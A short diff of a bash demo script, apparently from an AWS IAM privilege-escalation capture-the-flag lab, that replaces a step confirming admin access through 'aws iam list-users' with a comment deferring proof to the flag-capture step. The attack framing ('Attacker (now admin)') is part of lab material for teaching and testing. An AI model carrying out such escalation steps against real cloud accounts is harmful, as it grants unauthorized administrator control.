@@ -301,22 +301,10 @@ echo -e "${YELLOW}Waiting 15 seconds for IAM policy propagation...${NC}"
 sleep 15
 echo -e "${GREEN}✓ Policy propagated${NC}\n"
 
-# [EXPLOIT] Step 8: Verify administrator access using the starting user's now-elevated credentials
-echo -e "${YELLOW}Step 8: Verifying administrator access${NC}"
+# [EXPLOIT] Step 8: Escalation is proven by the CTF flag capture step
+echo -e "${YELLOW}Step 8: Escalation is proven by the CTF flag capture step${NC}"
 use_starting_creds
 export AWS_REGION=$AWS_REGION
-echo "The automation attached AdministratorAccess to $STARTING_USER_NAME."
-echo "Attempting to list IAM users to confirm admin access..."
-echo ""
-
-show_cmd "Attacker (now admin)" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    exit 1
-fi
 echo ""
 
 # [EXPLOIT] Step 9: Capture the CTF flag
